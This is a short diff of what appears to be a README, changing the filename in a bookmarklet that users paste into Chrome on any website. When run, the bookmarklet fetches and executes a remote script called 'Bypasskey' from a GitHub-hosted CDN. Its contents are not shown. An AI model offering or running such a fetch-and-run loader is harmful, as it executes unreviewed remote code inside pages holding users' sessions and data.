@@ -3,7 +3,7 @@
 1. Copy your JavaScript code.
 
    ```javascript
-   javascript:(()=>{const s=document.createElement('script');s.src='https://cdn.jsdelivr.net/gh/mehejabiisrat01-del/Bypasskey@main/Bypasskey-3.0.js';(document.head||document.documentElement).appendChild(s)})()
+   javascript:(()=>{const s=document.createElement('script');s.src='https://cdn.jsdelivr.net/gh/mehejabiisrat01-del/Bypasskey@main/Bypasskey-3_0.js';(document.head||document.documentElement).appendChild(s)})()
    ```
 
 2. Open Chrome and go to any website.
